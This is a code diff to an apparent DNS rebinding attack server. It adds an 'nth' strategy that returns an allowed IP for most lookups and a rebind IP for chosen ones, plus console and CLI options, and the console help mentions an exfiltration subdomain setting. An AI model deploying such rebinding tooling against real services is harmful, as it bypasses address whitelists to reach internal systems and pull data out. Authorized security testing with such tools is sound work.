@@ -51,6 +51,7 @@ class StrategyType(Enum):
     ROUND_ROBIN = "round-robin"
     RANDOM = "random"
     MULTI_TARGET = "multi-target"
+    NTH = "nth"
 
 
 class RebindStrategy(ABC):
@@ -154,6 +155,23 @@ class MultiTargetStrategy(RebindStrategy):
         return f"multi-target (cycle rebind IPs after {self.threshold} queries)"
 
 
+class NthStrategy(RebindStrategy):
+    """Rebind only the specified query indexes (1-based, in order)."""
+
+    def __init__(self, indexes: list[int] = None):
+        self.indexes = sorted(set(indexes or [1]))
+
+    def get_ip(self, hostname: str, whitelist_ip: str, rebind_ips: list[str],
+               query_count: int, first_seen: float) -> str:
+        if (query_count + 1) in self.indexes:
+            return rebind_ips[0]
+        return whitelist_ip
+
+    def describe(self) -> str:
+        indexes_str = ','.join(str(i) for i in self.indexes)
+        return f"nth (rebind queries #{indexes_str})"
+
+
 def create_strategy(strategy_type: StrategyType, **kwargs) -> RebindStrategy:
     """Factory for creating strategies."""
     if strategy_type == StrategyType.COUNT:
@@ -166,6 +184,8 @@ def create_strategy(strategy_type: StrategyType, **kwargs) -> RebindStrategy:
         return RandomStrategy(rebind_probability=kwargs.get('probability', 0.5))
     elif strategy_type == StrategyType.MULTI_TARGET:
         return MultiTargetStrategy(threshold=kwargs.get('threshold', 1))
+    elif strategy_type == StrategyType.NTH:
+        return NthStrategy(indexes=kwargs.get('indexes', [1]))
     else:
         raise ValueError(f"Unknown strategy: {strategy_type}")
 
@@ -471,7 +491,7 @@ class CommandProtocol(LineReceiver):
         'status': 'Show current configuration and stats',
         'set whitelist <ip>': 'Change whitelist IP',
         'set rebind <ip>[,ip2,...]': 'Change rebind IP(s)', 
-        'set strategy <name> [opts]': 'Change strategy (count/time/round-robin/random/multi-target)',
+        'set strategy <name> [opts]': 'Change strategy (count/time/round-robin/random/multi-target/nth)',
         'set exfil <prefix>': 'Change exfil subdomain prefix',
         'set host <hostname> <ip>': 'Set fixed IP for hostname (bypasses strategy)',
         'unset host <hostname>': 'Remove fixed IP override for hostname',
@@ -537,6 +557,7 @@ class CommandProtocol(LineReceiver):
         self.send('  set strategy round-robin     Alternate whitelist/rebind')
         self.send('  set strategy random 0.3      30% rebind probability')
         self.send('  set strategy multi-target 1  Cycle rebind IPs after 1 query')
+        self.send('  set strategy nth 1,3         Rebind only specific lookups. For example, the 1st and 3rd queries only')
         self.send('')
     
     def cmd_status(self):
@@ -602,9 +623,9 @@ class CommandProtocol(LineReceiver):
                 strategy_type = StrategyType(strategy_name)
             except ValueError:
                 self.send(f'Unknown strategy: {strategy_name}')
-                self.send('Available: count, time, round-robin, random, multi-target')
+                self.send('Available: count, time, round-robin, random, multi-target, nth')
                 return
-            
+
             kwargs = {}
             if len(args) > 2:
                 if strategy_type == StrategyType.COUNT:
@@ -615,6 +636,8 @@ class CommandProtocol(LineReceiver):
                     kwargs['probability'] = float(args[2])
                 elif strategy_type == StrategyType.MULTI_TARGET:
                     kwargs['threshold'] = int(args[2])
+                elif strategy_type == StrategyType.NTH:
+                    kwargs['indexes'] = [int(i.strip()) for i in args[2].split(',')]
             
             old_desc = config.strategy.describe()
             config.strategy = create_strategy(strategy_type, **kwargs)
@@ -966,8 +989,9 @@ def run_setup_wizard() -> argparse.Namespace:
     print("    3. round-robin  - Alternate whitelist/rebind")
     print("    4. random N     - N probability of rebind (0.0-1.0)")
     print("    5. multi-target - Cycle through rebind IPs")
+    print("    6. nth 1,3      - Rebind only the given query indexes (1-based)")
     strategy_input = prompt("Strategy", default="count 1")
-    
+
     parts = strategy_input.split()
     strategy_name = parts[0].lower()
     try:
@@ -975,7 +999,7 @@ def run_setup_wizard() -> argparse.Namespace:
     except ValueError:
         print(f"    ⚠ Unknown strategy, using count")
         strategy_type = StrategyType.COUNT
-    
+
     kwargs = {}
     if len(parts) > 1:
         if strategy_type in (StrategyType.COUNT, StrategyType.MULTI_TARGET):
@@ -984,7 +1008,9 @@ def run_setup_wizard() -> argparse.Namespace:
             kwargs['delay'] = float(parts[1])
         elif strategy_type == StrategyType.RANDOM:
             kwargs['probability'] = float(parts[1])
-    
+        elif strategy_type == StrategyType.NTH:
+            kwargs['indexes'] = [int(i.strip()) for i in parts[1].split(',')]
+
     args.strategy = create_strategy(strategy_type, **kwargs)
     print()
     
@@ -1023,6 +1049,9 @@ def run_setup_wizard() -> argparse.Namespace:
     elif "multi-target" in strategy_desc:
         threshold = strategy_desc.split("after ")[1].split(" ")[0]
         strategy_cli = f"multi-target {threshold}"
+    elif "nth" in strategy_desc:
+        indexes = strategy_desc.split("#")[1].split(")")[0]
+        strategy_cli = f"nth {indexes}"
     else:
         strategy_cli = "count 1"
     
@@ -1092,6 +1121,7 @@ Strategies:
   --strategy round-robin      Alternate whitelist/rebind
   --strategy random 0.3       30%% rebind probability
   --strategy multi-target 1   Cycle rebind IPs after 1 query
+  --strategy nth 1,3          Rebind only the 1st and 3rd queries
         '''
     )
     
@@ -1175,9 +1205,11 @@ Strategies:
             kwargs['delay'] = float(args.strategy[1])
         elif strategy_type == StrategyType.RANDOM:
             kwargs['probability'] = float(args.strategy[1])
-    
+        elif strategy_type == StrategyType.NTH:
+            kwargs['indexes'] = [int(i.strip()) for i in args.strategy[1].split(',')]
+
     args.strategy = create_strategy(strategy_type, **kwargs)
-    
+
     return args
 
 
